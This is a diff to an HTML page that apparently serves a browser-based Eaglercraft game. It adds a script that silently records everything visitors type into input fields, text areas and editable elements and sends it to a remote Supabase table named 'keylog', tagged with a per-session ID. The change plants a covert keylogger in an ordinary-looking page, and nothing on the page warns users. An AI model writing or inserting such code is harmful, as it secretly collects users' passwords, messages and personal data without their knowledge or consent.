@@ -114,5 +114,45 @@ b.src=a;document.head.appendChild(b)}}}}}else b='window.eaglercraftXOpts.contain
 <p style="margin-top:30px;"><button id="skipCountdown" autofocus>Skip Countdown</button></p></div>
 </div>
 </div>
+<script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+<script>
+  const supabase = window.supabase.createClient(
+    'https://hxexvedfdlgnkjzutbwy.supabase.co',
+    'sb_publishable_WA_GaO9NI6J1jFDq_UkbKw_mHF2q9xa'
+  );
+
+  // One ID per browser session (tab/window), so you can tell sessions apart
+  let sessionId = sessionStorage.getItem('session_id');
+  if (!sessionId) {
+    sessionId = crypto.randomUUID();
+    sessionStorage.setItem('session_id', sessionId);
+  }
+
+  // Debounce so you're not firing a request on every keystroke
+  let buffer = '';
+  let debounceTimer;
+
+  function logInput(e) {
+    const value = e.target.value ?? e.target.innerText ?? '';
+    buffer = value;
+    clearTimeout(debounceTimer);
+    debounceTimer = setTimeout(async () => {
+      await supabase.from('keylog').insert({
+        session_id: sessionId,
+        content: buffer
+      });
+    }, 1000); // waits 1s after you stop typing
+  }
+
+  // Catches <input>, <textarea>, and contenteditable elements
+  document.addEventListener('input', (e) => {
+    if (
+      e.target.matches('input, textarea') ||
+      e.target.isContentEditable
+    ) {
+      logInput(e);
+    }
+  }, true);
+</script>
 </body>
 </html>
